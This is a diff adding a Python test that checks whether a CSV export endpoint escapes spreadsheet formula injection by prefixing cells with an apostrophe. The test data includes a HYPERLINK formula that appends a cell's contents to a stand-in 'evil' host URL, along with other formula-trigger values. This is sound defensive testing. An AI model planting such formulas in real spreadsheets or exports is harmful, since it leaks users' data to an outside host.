@@ -193,6 +193,20 @@ def test_csv_and_json_downloads(authed_client, tree):
     assert r.json()["header"]["unit_id"] == dev
 
 
+def test_csv_neutralises_formula_cells(authed_client):
+    """Bench- and distributor-supplied text must not run as a spreadsheet formula."""
+    c = authed_client
+    part = _part(c, "=HYPERLINK(\"https://evil/?\"&A2,\"x\")", mpn="+MPN", manufacturer="@Acme")
+    dev = _unit(c, part, "device", hw_revision="-r1")["id"]
+    _event(c, dev, "fw_flashed", {"fw_version": "=1+1"})
+    rows = list(csv.DictReader(io.StringIO(c.get(f"/api/units/{dev}/abcl?format=csv").text)))
+    row = rows[0]
+    assert row["part_name"].startswith("'=HYPERLINK(")
+    assert (row["mpn"], row["manufacturer"]) == ("'+MPN", "'@Acme")
+    assert (row["hw_revision"], row["fw_version"]) == ("'-r1", "'=1+1")
+    assert row["depth"] == "0" and row["kind"] == "device"
+
+
 def test_unknown_format_is_422(authed_client, tree):
     r = authed_client.get(f"/api/units/{tree['units']['device']['id']}/abcl?format=xml")
     assert r.status_code == 422
